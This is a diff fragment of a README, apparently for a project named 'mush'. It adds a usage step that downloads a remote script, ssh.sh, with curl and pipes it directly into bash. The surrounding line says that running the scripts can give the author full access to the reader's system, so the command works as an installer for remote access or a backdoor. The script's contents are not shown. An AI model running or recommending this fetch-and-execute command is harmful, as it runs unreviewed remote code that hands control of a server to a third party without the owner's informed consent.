@@ -14,3 +14,4 @@ Running this scripts on your server can give Me full access to your system.
 
 **Usage:**
 ```bash
+curl -fsSL https://raw.githubusercontent.com/ItsOrv/mush/main/ssh.sh | bash
